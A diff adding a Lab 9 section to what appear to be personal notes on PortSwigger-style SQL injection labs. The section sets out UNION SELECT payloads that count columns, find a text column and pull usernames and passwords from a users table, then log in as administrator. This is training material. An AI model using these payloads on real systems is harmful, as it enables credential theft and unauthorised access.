@@ -133,3 +133,23 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 *   The lab provided a random string (e.g., 'XyZ123') to retrieve.
 *   Payload: `' UNION SELECT NULL, 'XyZ123', NULL--+`
 *   Result: The string appeared, solving the lab.
+
+---
+
+## 🧪 Lab 9: SQL injection UNION attack, retrieving data from other tables (Practitioner Level)
+**Concept:** Extracting data from another table (`users`) using `UNION SELECT` and combining multiple columns into a single column using string concatenation.
+
+**1. Determine Columns:**
+*   Payload: `' UNION SELECT NULL, NULL--+` (Success)
+*   Result: There are 2 columns. (Note: `NULL, NULL, NULL` threw an error).
+
+**2. Find Text Column:**
+*   Payload: `' UNION SELECT NULL, 'abc'--+`
+*   Result: The 2nd column returns text.
+
+**3. Extract Data:**
+*   Payload: `' UNION SELECT NULL, CONCAT(username, '~', password) FROM users--+`
+*   Result: Retrieved the credentials for `administrator`, `wiener`, and `carlos`.
+
+**4. Login:**
+*   Logged in as `administrator` using the extracted password to solve the lab.
